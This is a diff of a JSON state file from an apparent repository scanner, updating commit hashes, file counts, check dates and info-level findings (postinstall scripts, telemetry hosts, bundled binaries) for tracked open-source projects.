-    "commit": "89f5ba6b8a5b4ee8e43108e4ac482ae519268ec1",
-    "firstRead": "2026-12-24",
+    "commit": "ef86b90ff2cb3f69c9b69e939200961094e67302",
+    "firstRead": "2026-12-25",
     "checkedAt": "2026-12-25",
     "regras": 6,
-    "files": 535,
-    "filesSha256": "996231c5be948389305d33d3b51f697ba727ece1a1889cb11859cbc484b9a65d",
+    "files": 538,
+    "filesSha256": "d3ccc6132726f5df6d75a9aee166494eeaf0845db6070bb92a6c5d41e19d3987",
     "reading": {
      "large": 0,
      "overLimit": 0,
@@ -31981,15 +33235,14 @@
     },
     "findings": [],
     "changes": {
-     "from": "df77b24898c8c265887fa309f07fd8f76dc695ef",
-     "at": "2026-12-31",
+     "from": "89f5ba6b8a5b4ee8e43108e4ac482ae519268ec1",
+     "at": "2027-01-01",
      "findings": [],
-     "rulesChanged": true,
      "instructions": {
       "files": [],
       "lines": 0
      },
-     "added": 4,
+     "added": 5,
      "removed": 0,
      "scripts": [],
      "access": {
@@ -32091,11 +33344,11 @@
    }
   },
   "kalil0321/reverse-api-engineer": {
-   "checkedAt": "2026-12-28",
-   "commit": "dca472c9d3ac82ec568c71670dd68b83a2abfd19",
+   "checkedAt": "2027-01-01",
+   "commit": "4d95d48c999773c5bac4277dedcf63f9f7664c0b",
    "regras": 6,
-   "files": 215,
-   "filesSha256": "096526fe643ffab555965df7e8efe26cd7a72c5583f0f1b8eba4af389712fcf6",
+   "files": 220,
+   "filesSha256": "c04e26117e75099f3d7ce71c32eb0a26c23b9e245b7157bc83881e3dd8c302a1",
    "reading": {
     "large": 0,
     "overLimit": 0,
@@ -32298,35 +33551,54 @@
       "lfs": 0
      },
      "findings": []
+    },
+    {
+     "commit": "4d95d48c999773c5bac4277dedcf63f9f7664c0b",
+     "firstRead": "2027-01-01",
+     "checkedAt": "2027-01-01",
+     "regras": 6,
+     "files": 220,
+     "filesSha256": "c04e26117e75099f3d7ce71c32eb0a26c23b9e245b7157bc83881e3dd8c302a1",
+     "reading": {
+      "large": 0,
+      "overLimit": 0,
+      "binaries": 0,
+      "otherSource": 27,
+      "links": 0,
+      "submodules": 0,
+      "lfs": 0
+     },
+     "findings": []
     }
    ],
    "released": {
-    "commit": "b2e30a0b2e94c7f36b93f5ff5df92b5b5a71cca3",
-    "firstRead": "2026-12-24",
-    "checkedAt": "2026-12-24",
-    "regras": 4,
-    "files": 121,
-    "filesSha256": "d8158dffed9c6f161116a9428e701a55b6a7b8702cdf7cdee148314caa9b0582",
+    "commit": "3a4443a404ac90fe197e6cfadc04840a462d7c4c",
+    "firstRead": "2026-12-25",
+    "checkedAt": "2026-12-25",
+    "regras": 6,
+    "files": 168,
+    "filesSha256": "d3f17f9ecc3958d731cbe39a4f7b22a3ff9299f1dba80f28c43b25415c2df9b3",
     "reading": {
      "large": 0,
      "overLimit": 0,
      "binaries": 0,
-     "otherSource": 24
+     "otherSource": 24,
+     "links": 0,
+     "submodules": 0,
+     "lfs": 0
     },
     "findings": [],
     "changes": {
-     "from": "2fdabfae9fa7bd3ac85d8f502f8a91ac22ffc639",
-     "at": "2026-12-31",
+     "from": "b2e30a0b2e94c7f36b93f5ff5df92b5b5a71cca3",
+     "at": "2027-01-01",
      "findings": [],
+     "rulesChanged": true,
      "instructions": {
-      "files": [
-       "skills/reverse-api-engineer/SKILL.md",
-       "skills/reverse-api-engineer/references/troubleshooting.md"
-      ],
-      "lines": 14
+      "files": [],
+      "lines": 0
      },
-     "added": 105,
-     "removed": 50,
+     "added": 52,
+     "removed": 2,
      "scripts": [],
      "access": {
       "tools": [],
@@ -32421,11 +33693,11 @@
    }
   },
   "karanb192/cache-tax": {
-   "checkedAt": "2026-12-31",
-   "commit": "12e70ead04dd5b9d1d3ac737d4520e7ae4b902a9",
+   "checkedAt": "2027-01-01",
+   "commit": "9d7e866f46a43427ab82372b866de0686acfbdcf",
    "regras": 6,
    "files": 8,
-   "filesSha256": "7de69c1731c665f8598638fd5654b30e027faeb85c7cd49726c29a2221b2b50e",
+   "filesSha256": "6f771e4daaef01fa25390de67b967e0097ca25d09762d09939ef61d8744891ec",
    "reading": {
     "large": 0,
     "overLimit": 0,
@@ -32628,6 +33900,30 @@
      "regras": 6,
      "files": 8,
      "filesSha256": "7de69c1731c665f8598638fd5654b30e027faeb85c7cd49726c29a2221b2b50e",
+     "reading": {
+      "large": 0,
+      "overLimit": 0,
+      "binaries": 0,
+      "otherSource": 0,
+      "links": 0,
+      "submodules": 0,
+      "lfs": 0
+     },
+     "findings": [
+      {
+       "id": "hooks",
+       "level": "info",
+       "file": "codex/hooks/hooks.json"
+      }
+     ]
+    },
+    {
+     "commit": "9d7e866f46a43427ab82372b866de0686acfbdcf",
+     "firstRead": "2027-01-01",
+     "checkedAt": "2027-01-01",
+     "regras": 6,
+     "files": 8,
+     "filesSha256": "6f771e4daaef01fa25390de67b967e0097ca25d09762d09939ef61d8744891ec",
      "reading": {
       "large": 0,
       "overLimit": 0,
@@ -33464,17 +34760,20 @@
     }
    ],
    "released": {
-    "commit": "0caf47151adf3ebf665183a867bf16558972fa01",
-    "firstRead": "2026-12-24",
-    "checkedAt": "2026-12-24",
-    "regras": 4,
+    "commit": "5867973fe431efb2620306197925811d051d0fc8",
+    "firstRead": "2026-12-25",
+    "checkedAt": "2026-12-25",
+    "regras": 6,
     "files": 1500,
-    "filesSha256": "75e43c36145a416fbfb8bd3a019801406e711a4c69239ae3947e5b4fe2bfb3a8",
+    "filesSha256": "56ffbf82c49bdd4c4b87f93e1d29385368caa7743ec88647e9ae52cb91acc8a1",
     "reading": {
-     "large": 9,
-     "overLimit": 4842,
-     "binaries": 2,
-     "otherSource": 3321
+     "large": 10,
+     "overLimit": 4773,
+     "binaries": 1,
+     "otherSource": 3285,
+     "links": 0,
+     "submodules": 0,
+     "lfs": 0
     },
     "findings": [
      {
@@ -33491,22 +34790,16 @@
      }
     ],
     "changes": {
-     "from": "ec7822546525eb5b1bb26940eb8c09e52305337a",
-     "at": "2026-12-31",
+     "from": "0caf47151adf3ebf665183a867bf16558972fa01",
+     "at": "2027-01-01",
      "findings": [],
+     "rulesChanged": true,
      "instructions": {
-      "files": [
-       ".agents/skills/frontend-data-fetching/SKILL.md",
-       ".agents/skills/how-to-write-component/SKILL.md",
-       ".agents/skills/how-to-write-component/references/data.md",
-       ".agents/skills/how-to-write-component/references/ownership.md",
-       "api/AGENTS.md",
-       "api/tests/AGENTS.md"
-      ],
-      "lines": 222
+      "files": [],
+      "lines": 0
      },
-     "added": 135,
-     "removed": 177,
+     "added": 742,
+     "removed": 1382,
      "scripts": [],
      "access": {
       "tools": [],
@@ -34785,11 +36078,11 @@
    ]
   },
   "mitmproxy/mitmproxy": {
-   "checkedAt": "2026-12-31",
-   "commit": "abf5ac41a50f1e043e03b56ed019df5a8e283c11",
+   "checkedAt": "2027-01-01",
+   "commit": "42bdf41b5d9943fcdb984ad2c27b81fbf24a9fc8",
    "regras": 6,
    "files": 321,
-   "filesSha256": "26b79d62fd96e346ecfb419709f76d028b8a2d3643c085a64c14da868cf7ef85",
+   "filesSha256": "09b37cbde2946ad72869bae675495fa8380a96edb5c927319c14bce08389b4f3",
    "reading": {
     "large": 1,
     "overLimit": 0,
@@ -34999,6 +36292,30 @@
      "regras": 6,
      "files": 321,
      "filesSha256": "26b79d62fd96e346ecfb419709f76d028b8a2d3643c085a64c14da868cf7ef85",
+     "reading": {
+      "large": 1,
+      "overLimit": 0,
+      "binaries": 1,
+      "otherSource": 75,
+      "links": 0,
+      "submodules": 0,
+      "lfs": 0
+     },
+     "findings": [
+      {
+       "id": "binario",
+       "level": "info",
+       "file": "test/wg-test-client/windows-x86_64.exe"
+      }
+     ]
+    },
+    {
+     "commit": "42bdf41b5d9943fcdb984ad2c27b81fbf24a9fc8",
+     "firstRead": "2027-01-01",
+     "checkedAt": "2027-01-01",
+     "regras": 6,
+     "files": 321,
+     "filesSha256": "09b37cbde2946ad72869bae675495fa8380a96edb5c927319c14bce08389b4f3",
      "reading": {
       "large": 1,
       "overLimit": 0,
@@ -35434,17 +36751,20 @@
     }
    ],
    "released": {
-    "commit": "ba645474d8d272076596e61bfa81f49c05f38307",
-    "firstRead": "2026-12-24",
-    "checkedAt": "2026-12-24",
-    "regras": 4,
+    "commit": "20075509ce2717af1d8a2ea545511ec1fcd519dc",
+    "firstRead": "2026-12-25",
+    "checkedAt": "2026-12-25",
+    "regras": 6,
     "files": 27,
-    "filesSha256": "b319e5206433767547d7fbafa9dbb356ea520265234b366abc136a463c61436d",
+    "filesSha256": "22a0f19c3042da1d288e115dfab47abfcf1ade4a5ad95093c8b3ab84419a2937",
     "reading": {
      "large": 0,
      "overLimit": 0,
      "binaries": 0,
-     "otherSource": 2
+     "otherSource": 2,
+     "links": 0,
+     "submodules": 0,
+     "lfs": 0
     },
     "findings": [
      {
@@ -35468,9 +36788,10 @@
      }
     ],
     "changes": {
-     "from": "c080f10330140e187e139bcedaa7edade5faa396",
-     "at": "2026-12-31",
+     "from": "ba645474d8d272076596e61bfa81f49c05f38307",
+     "at": "2027-01-01",
      "findings": [],
+     "rulesChanged": true,
      "instructions": {
       "files": [],
       "lines": 0
@@ -35493,11 +36814,11 @@
    ]
   },
   "msitarzewski/agency-agents": {
-   "checkedAt": "2026-12-28",
-   "commit": "fd23acfd643df79c208da537d94a2ba7afc1fe6a",
+   "checkedAt": "2027-01-01",
+   "commit": "74c8bb7343a5d86dacb5498d866e97fd772104d0",
    "regras": 6,
    "files": 46,
-   "filesSha256": "04ed617513015054139f32178e1f30cd57f3af573b53e34828ba177f2e77d9d6",
+   "filesSha256": "a34302154a48dd69063589aeff1ed9c87c2e825141f51596b401ea44f03b84e2",
    "reading": {
     "large": 0,
     "overLimit": 0,
@@ -35585,18 +36906,25 @@
       "lfs": 0
      },
      "findings": []
+    },
+    {
+     "commit": "74c8bb7343a5d86dacb5498d866e97fd772104d0",
+     "firstRead": "2027-01-01",
+     "checkedAt": "2027-01-01",
+     "regras": 6,
+     "files": 46,
+     "filesSha256": "a34302154a48dd69063589aeff1ed9c87c2e825141f51596b401ea44f03b84e2",
+     "reading": {
+      "large": 0,
+      "overLimit": 0,
+      "binaries": 0,
+      "otherSource": 0,
+      "links": 0,
+      "submodules": 0,
+      "lfs": 0
+     },
+     "findings": []
     }
-   ],
-   "agentFiles": [
-    "design/design-ui-designer.md",
-    "design/design-ux-researcher.md",
-    "engineering/engineering-code-reviewer.md",
-    "engineering/engineering-codebase-onboarding-engineer.md",
-    "engineering/engineering-minimal-change-engineer.md",
-    "product/product-feedback-synthesizer.md",
-    "product/product-manager.md",
-    "project-management/project-management-meeting-notes-specialist.md",
-    "testing/testing-accessibility-auditor.md"
    ],
    "released": {
     "commit": "20fd2f1b9838dca07b0946d2665d101e43c1a465",
@@ -35615,7 +36943,18 @@
      "lfs": 0
     },
     "findings": []
-   }
+   },
+   "agentFiles": [
+    "design/design-ui-designer.md",
+    "design/design-ux-researcher.md",
+    "engineering/engineering-code-reviewer.md",
+    "engineering/engineering-codebase-onboarding-engineer.md",
+    "engineering/engineering-minimal-change-engineer.md",
+    "product/product-feedback-synthesizer.md",
+    "product/product-manager.md",
+    "project-management/project-management-meeting-notes-specialist.md",
+    "testing/testing-accessibility-auditor.md"
+   ]
   },
   "multimodal-art-projection/YuE": {
    "checkedAt": "2026-12-25",
@@ -36030,17 +37369,20 @@
     }
    ],
    "released": {
-    "commit": "1dd2835935b2a0488ad78ee2d4e2bfb34994774c",
-    "firstRead": "2026-12-15",
-    "checkedAt": "2026-12-15",
-    "regras": 4,
+    "commit": "016154a4823ee08fdef1b15645a889ef2ee80a74",
+    "firstRead": "2026-12-25",
+    "checkedAt": "2026-12-25",
+    "regras": 6,
     "files": 1500,
-    "filesSha256": "aa9957b00bc35414429ffba7d3a36628276127216a8af55f05e5a7a69bc0d9b5",
+    "filesSha256": "58fa6027baefcf323e97c1c0dacb6ab8d6efa61696cc53b707ee4fddd77841cb",
     "reading": {
      "large": 0,
-     "overLimit": 14363,
+     "overLimit": 14914,
      "binaries": 0,
-     "otherSource": 1793
+     "otherSource": 1863,
+     "links": 0,
+     "submodules": 0,
+     "lfs": 0
     },
     "findings": [
      {
@@ -36059,76 +37401,77 @@
      }
     ],
     "changes": {
-     "from": "cdce6304b4de6474d70f0e5e7e6b081c219a33ca",
-     "at": "2026-12-22",
+     "from": "1dd2835935b2a0488ad78ee2d4e2bfb34994774c",
+     "at": "2027-01-01",
      "findings": [],
+     "rulesChanged": true,
      "instructions": {
       "files": [
-       ".agents/skills/agent-design-language/SKILL.md",
-       ".agents/skills/conventions/SKILL.md",
-       ".agents/skills/create-agent-runtime-eval/building.md",
-       ".agents/skills/create-community-node-lint-rule/SKILL.md",
-       ".agents/skills/create-community-node-lint-rule/reference.md",
-       ".agents/skills/create-pr/SKILL.md",
+       ".agents/skills/community-pr-readiness-check/SKILL.md",
+       ".agents/skills/community-pr-readiness-check/reference/checks.md",
+       ".agents/skills/community-pr-readiness-check/reference/label-flow.md",
+       ".agents/skills/context-mcp-qa/SKILL.md",
        ".agents/skills/db-migrations/SKILL.md",
-       ".agents/skills/migrate-module/SKILL.md",
        ".agents/skills/public-api/SKILL.md",
-       ".agents/skills/spec-driven-development/SKILL.md",
-       ".agents/skills/ui-review/references/settings-pages.md",
+       ".agents/skills/ui-review/references/accessibility.md",
+       ".agents/skills/ui-review/references/components.md",
+       ".agents/skills/ui-review/references/contrast.md",
        ".agents/skills/unit-testing/SKILL.md",
-       ".claude/plugins/n8n/agents/developer.md",
+       ".agents/skills/unit-testing/references/frontend.md",
+       ".github/CLAUDE.md",
        "AGENTS.md",
-       "packages/@n8n/agents/AGENTS.md",
-       "packages/@n8n/ai-utilities/AGENTS.md",
+       "docker/AGENTS.md",
+       "docs/generated/sqlite-schema/agents.md",
+       "docs/generated/sqlite-schema/skill.md",
+       "packages/@n8n/api-types/AGENTS.md",
        "packages/@n8n/cli/docs/commands/package.md",
-       "packages/@n8n/code-task-contract/AGENTS.md",
-       "packages/@n8n/db/AGENTS.md",
-       "packages/@n8n/engine/AGENTS.md"
+       "packages/@n8n/cli/docs/commands/promotions.md",
+       "packages/@n8n/cli/skills/n8n-cli/SKILL.md"
       ],
-      "lines": 4017
+      "lines": 1683
      },
-     "added": 382,
-     "removed": 50,
+     "added": 1612,
+     "removed": 198,
      "scripts": [
       {
-       "file": "packages/@n8n/ai-gym-ts/package.json",
-       "name": "clean"
+       "file": "package.json",
+       "name": "build:checked"
       },
       {
-       "file": "packages/@n8n/ai-gym-ts/package.json",
-       "name": "dev"
+       "file": "package.json",
+       "name": "typecheck:frontend"
       },
       {
-       "file": "packages/@n8n/ai-gym-ts/package.json",
+       "file": "packages/@n8n/mcp-apps/package.json",
        "name": "typecheck"
       },
       {
-       "file": "packages/@n8n/ai-gym-ts/package.json",
+       "file": "packages/@n8n/nodes-langchain/package.json",
        "name": "build"
       },
       {
-       "file": "packages/@n8n/ai-gym-ts/package.json",
+       "file": "packages/@n8n/nodes-langchain/package.json",
        "name": "build:unchecked"
       },
       {
-       "file": "packages/@n8n/ai-gym-ts/package.json",
-       "name": "format"
-      },
-      {
-       "file": "packages/@n8n/ai-gym-ts/package.json",
-       "name": "format:check"
-      },
-      {
-       "file": "packages/@n8n/ai-gym-ts/package.json",
-       "name": "lint"
-      },
-      {
-       "file": "packages/@n8n/ai-gym-ts/package.json",
-       "name": "lint:fix"
-      },
-      {
-       "file": "packages/@n8n/ai-gym-ts/package.json",
+       "file": "packages/cli/package.json",
        "name": "watch"
+      },
+      {
+       "file": "packages/frontend/@n8n/chat/package.json",
+       "name": "typecheck"
+      },
+      {
+       "file": "packages/frontend/@n8n/composables/package.json",
+       "name": "typecheck"
+      },
+      {
+       "file": "packages/frontend/@n8n/design-system/package.json",
+       "name": "typecheck"
+      },
+      {
+       "file": "packages/frontend/@n8n/frontend-constants/package.json",
+       "name": "typecheck"
       }
      ],
      "access": {
@@ -36139,7 +37482,7 @@
    },
    "regras": 6,
    "skipped": "size",
-   "skippedAt": "2026-12-31"
+   "skippedAt": "2027-01-01"
   },
   "nextlevelbuilder/ui-ux-pro-max-skill": {
    "checkedAt": "2026-12-29",
@@ -36539,28 +37882,32 @@
     }
    ],
    "released": {
-    "commit": "813772fca40395c162d07851e652ce9f01d1c0f1",
-    "firstRead": "2026-12-24",
-    "checkedAt": "2026-12-24",
-    "regras": 4,
-    "files": 232,
-    "filesSha256": "278d15b2b44c4443d4d1d0f1be335f970b86f4e44fc7cca5c04cf2e242dc5d24",
+    "commit": "5d580c32798bb449a667760551e4aeec8c257093",
+    "firstRead": "2026-12-25",
+    "checkedAt": "2026-12-25",
+    "regras": 6,
+    "files": 233,
+    "filesSha256": "3bc68c279de8707c7ad999dedf621ccbcd65b5bbb64252ece1dba8eb05c54798",
     "reading": {
      "large": 0,
      "overLimit": 0,
      "binaries": 0,
-     "otherSource": 21
+     "otherSource": 21,
+     "links": 0,
+     "submodules": 0,
+     "lfs": 0
     },
     "findings": [],
     "changes": {
-     "from": "8b5fb8cac306bca82d2842e99231f3ff561955ef",
-     "at": "2026-12-31",
+     "from": "813772fca40395c162d07851e652ce9f01d1c0f1",
+     "at": "2027-01-01",
      "findings": [],
+     "rulesChanged": true,
      "instructions": {
       "files": [],
       "lines": 0
      },
-     "added": 5,
+     "added": 2,
      "removed": 0,
      "scripts": [],
      "access": {
@@ -37005,7 +38352,45 @@
    ],
    "regras": 6,
    "skipped": "size",
-   "skippedAt": "2026-12-31"
+   "skippedAt": "2027-01-01",
+   "released": {
+    "commit": "43b970b4769fb848cb8e551e2b03a8d587cf3cfb",
+    "firstRead": "2026-12-25",
+    "checkedAt": "2026-12-25",
+    "regras": 6,
+    "files": 1500,
+    "filesSha256": "4e69bfb498bd129ccb99e28c6185cef88d88160ee36d060da07da04b32d56f7f",
+    "reading": {
+     "large": 22,
+     "overLimit": 1442,
+     "binaries": 2,
+     "otherSource": 314,
+     "links": 0,
+     "submodules": 0,
+     "lfs": 0
+    },
+    "findings": [
+     {
+      "id": "pos-instalacao",
+      "level": "info",
+      "file": "package.json",
+      "linha": 13,
+      "trecho": "\"postinstall\": \"node ./scripts/postinstall.mjs\","
+     },
+     {
+      "id": "telemetria",
+      "level": "info",
+      "file": "apps/daemon/src/analytics.ts",
+      "linha": 50,
+      "trecho": "const DEFAULT_HOST = 'https://us.i.posthog.com';"
+     },
+     {
+      "id": "binario",
+      "level": "info",
+      "file": "tools/pack/resources/win/7zip/7z.dll"
+     }
+    ]
+   }
   },
   "obra/superpowers": {
    "checkedAt": "2026-12-25",
@@ -37245,11 +38630,11 @@
    ]
   },
   "ollama/ollama": {
-   "checkedAt": "2026-12-31",
-   "commit": "41fe6e017997178532a0ff4420bdc93f1cf95f7f",
+   "checkedAt": "2027-01-01",
+   "commit": "be38911b99a0b56b94728463d3b5e36dc92f11e8",
    "regras": 6,
-   "files": 880,
-   "filesSha256": "2ce591e7c59c46081bdc31b2b7c2e710c82faf41b1d57d01503f2081d7f9068f",
+   "files": 879,
+   "filesSha256": "d85b262539d4facba567d834ecd234e3dddd880e120cf3e804246859d74e2b4b",
    "reading": {
     "large": 0,
     "overLimit": 0,
@@ -37648,32 +39033,54 @@
       "lfs": 0
      },
      "findings": []
+    },
+    {
+     "commit": "be38911b99a0b56b94728463d3b5e36dc92f11e8",
+     "firstRead": "2027-01-01",
+     "checkedAt": "2027-01-01",
+     "regras": 6,
+     "files": 879,
+     "filesSha256": "d85b262539d4facba567d834ecd234e3dddd880e120cf3e804246859d74e2b4b",
+     "reading": {
+      "large": 0,
+      "overLimit": 0,
+      "binaries": 0,
+      "otherSource": 77,
+      "links": 0,
+      "submodules": 0,
+      "lfs": 0
+     },
+     "findings": []
     }
    ],
    "released": {
-    "commit": "e26e8ad74e547a85e3c723c7410cee2ffe87cedf",
-    "firstRead": "2026-12-24",
-    "checkedAt": "2026-12-24",
-    "regras": 4,
+    "commit": "74d2531df97827c4dad9e3fd1d4954eadd41d9c4",
+    "firstRead": "2026-12-25",
+    "checkedAt": "2026-12-25",
+    "regras": 6,
     "files": 893,
-    "filesSha256": "1f1577dd0fbcf06194642c1b2f8289c85570a3d45f282bab84ea56b2f8d8578d",
+    "filesSha256": "156d0cebd4c7b5cecb37c541f1d3edc4a85d90d2386ef7a815aafb185ba43079",
     "reading": {
      "large": 0,
      "overLimit": 0,
      "binaries": 0,
-     "otherSource": 113
+     "otherSource": 113,
+     "links": 0,
+     "submodules": 0,
+     "lfs": 0
     },
     "findings": [],
     "changes": {
-     "from": "4594b8afa0b82a8ba7eccb87d53c16a7a65ef0af",
-     "at": "2026-12-31",
+     "from": "e26e8ad74e547a85e3c723c7410cee2ffe87cedf",
+     "at": "2027-01-01",
      "findings": [],
+     "rulesChanged": true,
      "instructions": {
       "files": [],
       "lines": 0
      },
-     "added": 10,
-     "removed": 3,
+     "added": 1,
+     "removed": 0,
      "scripts": [],
      "access": {
       "tools": [],
@@ -37849,7 +39256,7 @@
    },
    "regras": 6,
    "skipped": "size",
-   "skippedAt": "2026-12-31"
+   "skippedAt": "2027-01-01"
   },
   "openai/codex": {
    "checkedAt": "2026-12-28",
@@ -38638,17 +40045,20 @@
     }
    ],
    "released": {
-    "commit": "cd6468b3fa292d0c1625ebf275e0221d14858b77",
-    "firstRead": "2026-12-21",
-    "checkedAt": "2026-12-21",
-    "regras": 4,
+    "commit": "dfc1d237aa85aace4f0a0b5d3dfd14a41626803a",
+    "firstRead": "2026-12-25",
+    "checkedAt": "2026-12-25",
+    "regras": 6,
     "files": 1500,
-    "filesSha256": "95bf3e32f76068df9e751fa794c32fe64b9dfcefd68f70645dd4212552f67bf9",
+    "filesSha256": "a78dc846882fea898c04cf471f7974ead3ca2e1f5e06e0c17b42f415dbc4a75c",
     "reading": {
      "large": 29,
-     "overLimit": 302,
+     "overLimit": 310,
      "binaries": 0,
-     "otherSource": 0
+     "otherSource": 0,
+     "links": 0,
+     "submodules": 0,
+     "lfs": 0
     },
     "findings": [
      {
@@ -38658,25 +40068,38 @@
      }
     ],
     "changes": {
-     "from": "ba1ff6f68a9f5ac8b0ef3275214765a0ec41a83f",
-     "at": "2026-12-28",
+     "from": "cd6468b3fa292d0c1625ebf275e0221d14858b77",
+     "at": "2027-01-01",
      "findings": [],
+     "rulesChanged": true,
      "instructions": {
-      "files": [],
-      "lines": 0
+      "files": [
+       ".agent/skills/impeccable/SKILL.md",
+       ".agent/skills/impeccable/reference/document.md",
+       ".agent/skills/impeccable/reference/harden.md",
+       ".agent/skills/impeccable/reference/hooks.md",
+       ".agent/skills/impeccable/reference/new-work-world.md",
+       ".agents/skills/impeccable/SKILL.md",
+       ".agents/skills/impeccable/reference/document.md",
+       ".agents/skills/impeccable/reference/harden.md",
+       ".agents/skills/impeccable/reference/hooks.md",
+       ".agents/skills/impeccable/reference/new-work-world.md",
+       ".claude/skills/impeccable/SKILL.md",
+       ".claude/skills/impeccable/reference/document.md",
+       ".claude/skills/impeccable/reference/harden.md",
+       ".claude/skills/impeccable/reference/hooks.md",
+       ".claude/skills/impeccable/reference/new-work-world.md",
+       ".cursor/skills/impeccable/SKILL.md",
+       ".cursor/skills/impeccable/reference/document.md",
+       ".cursor/skills/impeccable/reference/harden.md",
+       ".cursor/skills/impeccable/reference/hooks.md",
+       ".cursor/skills/impeccable/reference/new-work-world.md"
+      ],
+      "lines": 835
      },
-     "added": 2,
+     "added": 26,
      "removed": 0,
-     "scripts": [
-      {
-       "file": "package.json",
-       "name": "prepublishOnly"
-      },
-      {
-       "file": "package.json",
-       "name": "check:pro-rules"
-      }
-     ],
+     "scripts": [],
      "access": {
       "tools": [],
       "hooks": []
@@ -38685,14 +40108,14 @@
    },
    "regras": 6,
    "skipped": "size",
-   "skippedAt": "2026-12-31"
+   "skippedAt": "2027-01-01"
   },
   "phaserjs/phaser": {
-   "checkedAt": "2026-12-25",
-   "commit": "f23171b8caf432b53c2600fe4bfdb40a608ea08e",
+   "checkedAt": "2027-01-01",
+   "commit": "b53cd9cd86a1d30d99249bd3f7d4b7025af08d91",
    "regras": 6,
    "files": 1500,
-   "filesSha256": "66e46a46231228d70b239d01044d73a951e94e4e9657a49a3d0499a135a4322d",
+   "filesSha256": "e23c1698359b4a72edc1faf11cd1076f7c1c5ff664d70dda8eefc5ce2d9227f9",
    "reading": {
     "large": 1,
     "overLimit": 829,
@@ -38798,15 +40221,33 @@
       "lfs": 0
      },
      "findings": []
+    },
+    {
+     "commit": "b53cd9cd86a1d30d99249bd3f7d4b7025af08d91",
+     "firstRead": "2027-01-01",
+     "checkedAt": "2027-01-01",
+     "regras": 6,
+     "files": 1500,
+     "filesSha256": "e23c1698359b4a72edc1faf11cd1076f7c1c5ff664d70dda8eefc5ce2d9227f9",
+     "reading": {
+      "large": 1,
+      "overLimit": 829,
+      "binaries": 0,
+      "otherSource": 0,
+      "links": 0,
+      "submodules": 0,
+      "lfs": 0
+     },
+     "findings": []
     }
    ],
    "released": {
-    "commit": "f23171b8caf432b53c2600fe4bfdb40a608ea08e",
-    "firstRead": "2026-12-11",
-    "checkedAt": "2026-12-25",
+    "commit": "b53cd9cd86a1d30d99249bd3f7d4b7025af08d91",
+    "firstRead": "2027-01-01",
+    "checkedAt": "2027-01-01",
     "regras": 6,
     "files": 1500,
-    "filesSha256": "66e46a46231228d70b239d01044d73a951e94e4e9657a49a3d0499a135a4322d",
+    "filesSha256": "e23c1698359b4a72edc1faf11cd1076f7c1c5ff664d70dda8eefc5ce2d9227f9",
     "reading": {
      "large": 1,
      "overLimit": 829,
@@ -38818,8 +40259,8 @@
     },
     "findings": [],
     "changes": {
-     "from": "6ec1b74c19b97045f2df23f7a3658fcd15d81ace",
-     "at": "2026-12-11",
+     "from": "f23171b8caf432b53c2600fe4bfdb40a608ea08e",
+     "at": "2027-01-01",
      "findings": [],
      "instructions": {
       "files": [],
@@ -38977,8 +40418,8 @@
    }
   },
   "radareorg/radare2": {
-   "checkedAt": "2026-12-31",
-   "commit": "7f48d0420c77cc7b1598c2e396f4877a711e2271",
+   "checkedAt": "2027-01-01",
+   "commit": "d370a3896b24b105d67b8017bc8ad9891b14e14b",
    "regras": 6,
    "files": 170,
    "filesSha256": "7a1c9d26d5c716a89caf6f02fd7072594ccbb64ab5b701cd680b6ad4296e4982",
@@ -38986,7 +40427,7 @@
     "large": 0,
     "overLimit": 0,
     "binaries": 0,
-    "otherSource": 2078,
+    "otherSource": 2079,
     "links": 0,
     "submodules": 0,
     "lfs": 0
@@ -39414,12 +40855,30 @@
       "lfs": 0
      },
      "findings": []
+    },
+    {
+     "commit": "d370a3896b24b105d67b8017bc8ad9891b14e14b",
+     "firstRead": "2027-01-01",
+     "checkedAt": "2027-01-01",
+     "regras": 6,
+     "files": 170,
+     "filesSha256": "7a1c9d26d5c716a89caf6f02fd7072594ccbb64ab5b701cd680b6ad4296e4982",
+     "reading": {
+      "large": 0,
+      "overLimit": 0,
+      "binaries": 0,
+      "otherSource": 2079,
+      "links": 0,
+      "submodules": 0,
+      "lfs": 0
+     },
+     "findings": []
     }
    ],
    "released": {
-    "commit": "7f48d0420c77cc7b1598c2e396f4877a711e2271",
-    "firstRead": "2026-12-31",
-    "checkedAt": "2026-12-31",
+    "commit": "d370a3896b24b105d67b8017bc8ad9891b14e14b",
+    "firstRead": "2027-01-01",
+    "checkedAt": "2027-01-01",
     "regras": 6,
     "files": 170,
     "filesSha256": "7a1c9d26d5c716a89caf6f02fd7072594ccbb64ab5b701cd680b6ad4296e4982",
@@ -39427,21 +40886,21 @@
      "large": 0,
      "overLimit": 0,
      "binaries": 0,
-     "otherSource": 2078,
+     "otherSource": 2079,
      "links": 0,
      "submodules": 0,
      "lfs": 0
     },
     "findings": [],
     "changes": {
-     "from": "1099b7785c70ad7cbfe67584d7de98faa341f16d",
-     "at": "2026-12-31",
+     "from": "7f48d0420c77cc7b1598c2e396f4877a711e2271",
+     "at": "2027-01-01",
      "findings": [],
      "instructions": {
       "files": [],
       "lines": 0
      },
-     "added": 2,
+     "added": 1,
      "removed": 0,
      "scripts": [],
      "access": {
@@ -40686,14 +42145,14 @@
    }
   },
   "ruvnet/ruflo": {
-   "checkedAt": "2026-12-31",
-   "commit": "4b56fa40d1684d34050b0c604c44d7fb14c3a4f9",
+   "checkedAt": "2027-01-01",
+   "commit": "03054363b7be7d988b771bd269af9c24b924dd47",
    "regras": 6,
    "files": 1500,
-   "filesSha256": "0e95dda6996dc8fd5914b0695ac7ea747be8be4e4a1ecceb228cd6569995348c",
+   "filesSha256": "3e0ecdce0a5f2d56f3da9a4acc18de30d0b93c68db85a08177ae121d6961f3f1",
    "reading": {
     "large": 6,
-    "overLimit": 3287,
+    "overLimit": 3300,
     "binaries": 5,
     "otherSource": 164,
     "links": 0,
@@ -40721,7 +42180,7 @@
     {
      "id": "pacote-recente",
      "level": "info",
-     "package": "npm:claude-flow@3.88.9"
+     "package": "npm:claude-flow@3.88.24"
     }
    ],
    "pacotes": [
@@ -41053,7 +42512,7 @@
      "session-persist": 24,
      "dependency-check": 56,
      "security-scan": 67,
-     "sparc-implement": 42,
+     "sparc-implement": 28,
      "sparc-refine": 40,
      "sparc-spec": 38,
      "monitor-stream": 24,
@@ -41073,6 +42532,7 @@
      "lora-learning": 91,
      "sublinear-solver": 95,
      "vector-quantization": 93,
+     "agent-teams-commandcode": 79,
      "agent-teams-grok": 67
     },
     "plugins": {
@@ -41113,7 +42573,7 @@
      "ruflo-arena": 37,
      "ruflo-goals": 436,
      "ruflo-music": 317,
-     "ruflo-sparc": 226,
+     "ruflo-sparc": 212,
      "ruflo-swarm": 195,
      "ruflo-core": 335,
      "ruflo-docs": 128,
